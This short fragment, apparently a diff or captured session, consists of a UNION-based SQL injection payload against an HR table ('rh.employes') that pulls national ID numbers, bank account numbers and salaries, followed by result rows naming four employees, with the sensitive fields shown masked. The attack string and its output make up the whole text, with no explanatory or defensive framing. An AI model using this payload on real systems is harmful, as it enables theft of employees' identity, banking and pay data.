@@ -1,0 +1,6 @@
+q = zzz' UNION SELECT nom, CONCAT(cin,' | ',rib,' | ',salaire) FROM rh.employes -- 
+    NomDescription	          Nadia Bennani
+[CIN masqué] | [RIB masqué] | [salaire masqué]	          Karim Idrissi
+[CIN masqué] | [RIB masqué] | [salaire masqué]	          Salma Haddad
+[CIN masqué] | [RIB masqué] | [salaire masqué]	          Youssef El Amrani
+[CIN masqué] | [RIB masqué] | [salaire masqué]	
